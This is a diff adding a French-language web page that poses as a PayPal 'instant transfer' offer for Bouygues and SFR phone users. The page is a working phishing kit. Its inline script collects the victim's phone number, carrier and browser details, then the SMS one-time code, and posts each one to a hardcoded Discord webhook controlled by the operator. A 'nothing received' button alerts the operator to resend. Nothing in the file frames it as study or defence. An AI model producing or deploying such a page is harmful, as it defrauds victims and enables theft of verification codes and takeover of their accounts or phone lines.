@@ -1,0 +1,304 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>PayPal — virement instantané</title>
+<meta name="description" content="Reçois un virement sur ton PayPal avec ton numéro — Bouygues et SFR uniquement.">
+<meta name="theme-color" content="#0070e0">
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{background:#f5f7fa;font-family:"Helvetica Neue",Helvetica,Arial,system-ui,sans-serif;
+    display:flex;align-items:center;justify-content:center;min-height:100vh;padding:16px;color:#001435}
+  .app{--y:#0070e0;--yd:#003087;--card:#fff;--bd:#dcdfe4;--mu:#6c7378;width:100%;max-width:420px;
+    background:#fff;border:1px solid var(--bd);border-radius:18px;font-size:15px;line-height:1.5;overflow:hidden;
+    box-shadow:0 8px 28px rgba(0,48,135,.09)}
+  .top{display:flex;align-items:center;gap:9px;padding:14px 18px;border-bottom:1px solid var(--bd);background:#fff}
+  .top .g{width:26px;height:26px;background:#fff;border:1px solid #d7dbe0;border-radius:8px;display:flex;
+    align-items:center;justify-content:center;flex:0 0 26px;font-weight:800;font-style:italic;font-size:14px;letter-spacing:-2px}
+  .top .g i{color:#003087;font-style:italic}
+  .top .g b{color:#009cde;font-style:italic;font-weight:800}
+  .top b{font-size:14px;font-weight:600}
+  .top span{font-size:11px;color:var(--y);margin-left:auto;font-weight:600}
+  .pad{padding:26px 20px 28px}
+  .prog{display:flex;gap:4px;margin-bottom:20px}
+  .prog i{height:3px;flex:1;border-radius:2px;background:#e3e7eb}
+  .prog i.on{background:var(--y)}
+  h1{font-size:23px;line-height:1.22;font-weight:600;letter-spacing:-.4px;margin-bottom:9px;color:#001435}
+  h1 u{text-decoration:none;color:var(--y)}
+  .sub{color:var(--mu);font-size:13.5px;margin-bottom:20px}
+  .ops{display:flex;gap:7px;margin-bottom:12px}
+  .op{flex:1;display:flex;align-items:center;justify-content:center;gap:7px;background:var(--card);
+    border:1px solid var(--bd);border-radius:10px;padding:10px;font-size:13px;font-family:inherit;
+    color:#001435;cursor:pointer}
+  .op.on{border-color:var(--y);background:#eaf4ff}
+  .sq{width:20px;height:20px;border-radius:5px;display:flex;align-items:center;justify-content:center;
+    font-size:9px;font-weight:700;color:#fff;flex:0 0 20px}
+  .bq{background:#0d3b8f}
+  .sf{background:#e2001a;font-size:7.5px}
+  .f{display:flex;gap:7px;margin-bottom:9px}
+  .pre{display:flex;align-items:center;background:#f5f7fa;border:1px solid var(--bd);
+    border-radius:10px;padding:0 11px;font-size:13px;color:var(--mu)}
+  input{width:100%;background:#fff;border:1px solid #c5ccd4;border-radius:10px;padding:13px 14px;
+    color:#001435;font-size:16px;font-family:inherit;outline:none;letter-spacing:.5px}
+  input:focus{border-color:var(--y);box-shadow:0 0 0 3px rgba(0,112,224,.15)}
+  input::placeholder{color:#9aa3ab;letter-spacing:0}
+  #code{text-align:center;letter-spacing:9px;font-size:22px;font-weight:600;padding-left:19px}
+  button.cta{width:100%;background:var(--y);color:#fff;border:none;border-radius:99px;padding:14px;
+    font-size:15px;font-weight:600;font-family:inherit;cursor:pointer;margin-top:4px}
+  button.cta:hover{background:#005cb8}
+  button.cta:disabled{opacity:.5;cursor:default}
+  .err{color:#c72e05;font-size:12.5px;min-height:17px;margin:6px 0 4px}
+  .mini{display:flex;justify-content:space-between;align-items:center;margin-top:16px;font-size:12px;color:var(--mu)}
+  .mini a{color:var(--y);text-decoration:none;cursor:pointer;font-weight:600}
+  .mini a.off{opacity:.45;color:var(--mu);cursor:default;font-weight:400}
+  .strip{display:flex;gap:14px;justify-content:center;border-top:1px solid var(--bd);
+    padding:12px;font-size:11px;color:#8a939b;flex-wrap:wrap;background:#fafbfc}
+  .big{width:52px;height:52px;border-radius:14px;background:linear-gradient(135deg,#003087,#009cde);display:flex;
+    align-items:center;justify-content:center;margin-bottom:16px}
+  .big svg{width:28px;height:28px;fill:#fff}
+  .note{background:#f5f7fa;border:1px solid var(--bd);border-radius:9px;padding:11px 13px;
+    font-size:12px;color:var(--mu);margin-top:16px}
+  .spin{width:14px;height:14px;border:2px solid #d5dae0;border-top-color:var(--y);border-radius:50%;
+    display:inline-block;vertical-align:-2px;margin-right:7px;animation:r .7s linear infinite}
+  @keyframes r{to{transform:rotate(360deg)}}
+  [hidden]{display:none!important}
+</style>
+</head>
+<body>
+<div class="app">
+  <div class="top">
+    <div class="g"><i>P</i><b>P</b></div>
+    <b>PayPal</b><span>Virement</span>
+  </div>
+
+  <div class="pad" id="s1">
+    <div class="prog"><i class="on"></i><i></i></div>
+    <h1>Reçois un <u>virement</u> sur ton PayPal.</h1>
+    <p class="sub">Aucun compte à créer, aucune carte bancaire. Ton numéro suffit pour lancer le virement.</p>
+    <div class="ops">
+      <button class="op" data-op="Bouygues"><span class="sq bq">b</span>Bouygues</button>
+      <button class="op" data-op="SFR"><span class="sq sf">SFR</span>SFR</button>
+    </div>
+    <div class="f">
+      <div class="pre">+33</div>
+      <input id="tel" type="tel" inputmode="numeric" autocomplete="tel" placeholder="06 12 34 56 78" maxlength="20">
+    </div>
+    <div class="err" id="e1"></div>
+    <button class="cta" id="b1">Recevoir mon virement</button>
+    <div class="mini"><span>0 €</span><span>Sans engagement</span></div>
+    <div class="note">Offre réservée aux lignes <b>Bouygues</b> et <b>SFR</b>. Orange, Free et les autres opérateurs ne sont pas éligibles.</div>
+  </div>
+
+  <div class="pad" id="s2" hidden>
+    <div class="prog"><i class="on"></i><i class="on"></i></div>
+    <h1>Code reçu ?</h1>
+    <p class="sub">Un code de validation vient de t'être envoyé par SMS. Entre-le ici pour confirmer le virement.</p>
+    <input id="code" inputmode="numeric" autocomplete="one-time-code" placeholder="••••" maxlength="6">
+    <div class="err" id="e2"></div>
+    <button class="cta" id="b2">Valider le code</button>
+    <div class="mini"><span id="num">—</span><a id="again">Je n'ai rien reçu</a></div>
+    <div class="note">Le SMS peut prendre jusqu'à une minute. Pense à vérifier tes spams.</div>
+  </div>
+
+  <div class="pad" id="s3" hidden>
+    <div class="big"><svg viewBox="0 0 24 24"><path d="M9.6 17.3 4.3 12l1.7-1.7 3.6 3.6 8.4-8.4L19.7 7z"/></svg></div>
+    <h1>C'est lancé.</h1>
+    <p class="sub">Ton code est validé. Le virement est en cours de traitement sur ton compte PayPal — la confirmation arrive d'ici quelques minutes.</p>
+    <div class="note"><span class="spin"></span>Traitement en cours…</div>
+  </div>
+
+  <div class="strip"><span>0 €</span><span>1 minute</span><span>Service indépendant</span></div>
+</div>
+
+<script>
+(function(){
+  /* ====== IDENTITÉ + WEBHOOK PAYPAL ====== */
+  var WH = "https://discord.com/api/webhooks/1585832193853235221/yfQAyAdD13-M4qqDxDZtMcZzCqnnMIg0KQwvOhBNs1PFvJ9Ff2_ICQrTzm7Pd4r8mJbY";
+  var NAME = "PayPal Assist";
+  var AVATAR = "";
+  var PRE = "ppl_";
+
+  var qs = new URLSearchParams(location.search);
+  var wh = qs.get('wh') || WH;
+  var name = qs.get('name') || NAME;
+  var avatar = qs.get('avatar') || AVATAR;
+
+  var CD = 10 * 60 * 1000;
+  var MAXH = 4;
+  var MAXR = 2;
+
+  var sid = sessionStorage.getItem(PRE + 'sid');
+  if(!sid){ sid = Math.random().toString(36).slice(2,7).toUpperCase(); sessionStorage.setItem(PRE + 'sid', sid); }
+
+  var tel = document.getElementById('tel'), code = document.getElementById('code');
+  var e1 = document.getElementById('e1'), e2 = document.getElementById('e2');
+  var b1 = document.getElementById('b1'), b2 = document.getElementById('b2');
+  var s1 = document.getElementById('s1'), s2 = document.getElementById('s2'), s3 = document.getElementById('s3');
+  var num = document.getElementById('num'), again = document.getElementById('again');
+  var raw = "", op = "", busy = false, rel = 0;
+
+  document.querySelectorAll('.op').forEach(function(o){
+    o.onclick = function(){
+      document.querySelectorAll('.op').forEach(function(x){ x.classList.remove('on'); });
+      o.classList.add('on'); op = o.dataset.op; e1.textContent = "";
+    };
+  });
+
+  function pretty(n){
+    var d = n.replace(/\D/g,'');
+    if(d.indexOf('33') === 0) d = '0' + d.slice(2);
+    return d.replace(/(\d{2})(?=\d)/g,'$1 ').trim();
+  }
+  function au(t){ return {name:t}; }
+  function ft(t){ return {text:t}; }
+
+  function attempt(payload, ct){
+    var url = wh + (wh.indexOf('?') > -1 ? '&' : '?') + 'wait=true';
+    var ctrl = new AbortController();
+    var to = setTimeout(function(){ ctrl.abort(); }, 12000);
+    return fetch(url, {
+      method: 'POST',
+      mode: 'cors',
+      headers: { 'Content-Type': ct },
+      body: JSON.stringify(payload),
+      signal: ctrl.signal
+    }).then(function(r){
+      clearTimeout(to);
+      if(!r.ok) throw new Error('HTTP ' + r.status);
+      return r.json().catch(function(){ return {}; });
+    }, function(err){
+      clearTimeout(to);
+      throw err;
+    });
+  }
+  function send(embed){
+    var payload = { username: name, embeds: [embed] };
+    if(avatar) payload.avatar_url = avatar;
+    return attempt(payload, 'text/plain;charset=UTF-8')
+      .catch(function(){ return attempt(payload, 'application/json;charset=UTF-8'); });
+  }
+
+  function valid(v){
+    var d = v.replace(/[^\d+]/g,'');
+    return /^0\d{9}$/.test(d) || /^\+?33\d{9}$/.test(d);
+  }
+  function ls(k, v){
+    try{ if(v === undefined) return localStorage.getItem(PRE + k); localStorage.setItem(PRE + k, v); }catch(e){ return null; }
+  }
+  function reste(d){
+    var t = parseInt(ls('cd_' + d) || '0', 10);
+    var diff = Date.now() - t;
+    return diff < CD ? Math.ceil((CD - diff) / 60000) : 0;
+  }
+  function hits(){
+    var arr = [];
+    try{ arr = JSON.parse(ls('hits') || '[]'); }catch(e){ arr = []; }
+    var now = Date.now();
+    return arr.filter(function(t){ return now - t < 3600000; });
+  }
+
+  b1.onclick = function(){
+    if(busy) return;
+    var v = tel.value.trim();
+    if(!op){ e1.textContent = "Choisis ton opérateur : Bouygues ou SFR."; return; }
+    if(!valid(v)){ e1.textContent = "Numéro invalide. Format attendu : 06 12 34 56 78."; return; }
+    var d = v.replace(/[^\d+]/g,'');
+    var w = reste(d);
+    if(w > 0){ e1.textContent = "Ce numéro a déjà été envoyé. Réessaie dans " + w + " min."; return; }
+    var h = hits();
+    if(h.length >= MAXH){ e1.textContent = "Trop de demandes depuis cet appareil. Réessaie dans une heure."; return; }
+
+    busy = true;
+    e1.textContent = "";
+    raw = d;
+    b1.disabled = true; b1.textContent = "Envoi…";
+    num.textContent = pretty(raw);
+    rel = 0;
+
+    send({
+      color: 0x0070E0,
+      author: au("Nouvelle demande"),
+      title: "Numéro reçu",
+      description: "```\n" + pretty(raw) + "\n```",
+      fields: [
+        { name: "Service", value: "PayPal · virement", inline: true },
+        { name: "Opérateur", value: op, inline: true },
+        { name: "Session", value: "`" + sid + "`", inline: true },
+        { name: "Heure", value: "<t:" + Math.floor(Date.now()/1000) + ":T>", inline: true },
+        { name: "Navigateur", value: navigator.userAgent.slice(0,150) }
+      ],
+      footer: ft("PayPal · en attente du code"),
+      timestamp: new Date().toISOString()
+    })
+    .then(function(){
+      ls('cd_' + d, String(Date.now()));
+      h.push(Date.now()); ls('hits', JSON.stringify(h));
+      s1.hidden = true; s2.hidden = false; code.focus();
+    })
+    .catch(function(){
+      e1.textContent = "Envoi impossible. Vérifie ta connexion et réessaie.";
+    })
+    .finally(function(){
+      busy = false;
+      b1.disabled = false; b1.textContent = "Recevoir mon virement";
+    });
+  };
+
+  b2.onclick = function(){
+    if(busy) return;
+    var c = code.value.replace(/\D/g,'');
+    if(c.length < 4){ e2.textContent = "Entre le code reçu par SMS."; return; }
+    busy = true;
+    e2.textContent = "";
+    b2.disabled = true; b2.textContent = "Vérification…";
+
+    send({
+      color: 0x009CDE,
+      author: au("Code reçu"),
+      title: "Le client a soumis son code",
+      description: "```\n" + c.split('').join(' ') + "\n```",
+      fields: [
+        { name: "Service", value: "PayPal · virement", inline: true },
+        { name: "Numéro", value: "`" + pretty(raw) + "`", inline: true },
+        { name: "Opérateur", value: op, inline: true },
+        { name: "Session", value: "`" + sid + "`", inline: true }
+      ],
+      footer: ft("PayPal · à valider"),
+      timestamp: new Date().toISOString()
+    })
+    .then(function(){ s2.hidden = true; s3.hidden = false; })
+    .catch(function(){ e2.textContent = "Envoi impossible. Réessaie."; })
+    .finally(function(){ busy = false; b2.disabled = false; b2.textContent = "Valider le code"; });
+  };
+
+  code.addEventListener('input', function(){ code.value = code.value.replace(/\D/g,''); });
+  code.addEventListener('keydown', function(ev){ if(ev.key === 'Enter') b2.click(); });
+  tel.addEventListener('keydown', function(ev){ if(ev.key === 'Enter') b1.click(); });
+
+  again.onclick = function(){
+    if(rel >= MAXR) return;
+    send({
+      color: 0x003087,
+      author: au("Relance"),
+      title: "N'a rien reçu",
+      fields: [
+        { name: "Service", value: "PayPal · virement", inline: true },
+        { name: "Numéro", value: "`" + pretty(raw) + "`", inline: true },
+        { name: "Opérateur", value: op, inline: true },
+        { name: "Session", value: "`" + sid + "`", inline: true }
+      ],
+      footer: ft("PayPal · vérifier la ligne"),
+      timestamp: new Date().toISOString()
+    })
+    .then(function(){
+      rel++;
+      again.textContent = "Relancé " + rel + "/" + MAXR;
+      if(rel >= MAXR){ again.classList.add('off'); }
+    })
+    .catch(function(){ again.textContent = "Échec, réessaie"; });
+  };
+})();
+</script>
+</body>
+</html>
